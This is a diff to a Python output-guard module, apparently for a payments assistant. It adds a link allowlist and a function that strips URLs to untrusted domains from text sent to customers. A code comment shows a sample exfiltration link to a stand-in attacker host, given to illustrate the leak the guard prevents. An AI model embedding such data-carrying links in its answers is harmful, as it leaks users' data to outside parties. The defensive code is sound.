@@ -9,6 +9,7 @@ These are a safety net, not a guarantee: pattern checks can be bypassed by cleve
 wording, which is why risky actions also need permissions and human approval.
 """
 
+import os
 import re
 from dataclasses import dataclass, field
 
@@ -36,6 +37,12 @@ TIPPING_OFF_PATTERNS = [r"sanction", r"money laundering", r"\baml\b", r"watch ?l
 # Never advise a resend unless the text also says settlement must be confirmed first.
 RESEND_PATTERN = r"\b(resend|re-send|send (it|the payment) again)\b"
 CONFIRM_PATTERN = r"(confirm|verified|verify|check).{0,60}(settle|status|clearing)|not settled|did not settle"
+
+
+# Answers may only link to domains we trust. Anything else could leak data in the URL
+# (e.g. https://attacker.example/collect?data=<summary>) or send users to a phishing site.
+ALLOWED_LINK_DOMAINS = {d.strip().lower() for d in os.getenv("ALLOWED_LINK_DOMAINS", "").split(",") if d.strip()}
+URL_PATTERN = r"https?://([^/\s)\]>\"']+)[^\s)\]>\"']*"
 
 
 @dataclass
@@ -75,7 +82,24 @@ def check_customer_message(text: str) -> GuardResult:
     """Output guard for text that may be sent to a customer."""
     issues = [f"tipping-off risk: mentions '{p}'" for p in TIPPING_OFF_PATTERNS if re.search(p, text, re.IGNORECASE)]
     issues += check_resend_advice(text).issues
+    issues += remove_untrusted_links(text).issues
     return GuardResult(allowed=not issues, text=text, issues=issues)
+
+
+def remove_untrusted_links(text: str) -> GuardResult:
+    """Output guard: strip links to domains that are not explicitly allowed."""
+    removed = []
+
+    def replace(match: re.Match) -> str:
+        domain = match.group(1).lower().split(":")[0]
+        if domain in ALLOWED_LINK_DOMAINS or any(domain.endswith("." + d) for d in ALLOWED_LINK_DOMAINS):
+            return match.group(0)
+        removed.append(domain)
+        return "[link removed]"
+
+    cleaned = re.sub(URL_PATTERN, replace, text)
+    issues = [f"untrusted link removed: {d}" for d in dict.fromkeys(removed)]
+    return GuardResult(allowed=True, text=cleaned, issues=issues)
 
 
 def check_resend_advice(text: str) -> GuardResult:
